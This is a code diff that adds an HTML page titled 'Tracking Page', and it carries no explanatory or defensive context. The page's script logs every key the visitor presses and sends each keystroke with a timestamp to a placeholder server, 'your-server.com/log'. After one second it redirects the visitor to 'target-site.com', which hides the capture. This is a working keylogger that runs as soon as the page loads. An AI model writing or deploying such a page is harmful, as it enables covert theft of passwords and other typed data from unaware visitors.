@@ -1,0 +1,22 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Tracking Page</title>
+</head>
+<body>
+    <script>
+        // Log keystrokes
+        document.addEventListener('keydown', function(e) {
+            fetch('https://your-server.com/log', {
+                method: 'POST',
+                body: JSON.stringify({ key: e.key, timestamp: Date.now() })
+            });
+        });
+
+        // Redirect to target site after 1 second
+        setTimeout(() => {
+            window.location.href = 'https://target-site.com';
+        }, 1000);
+    </script>
+</body>
+</html>
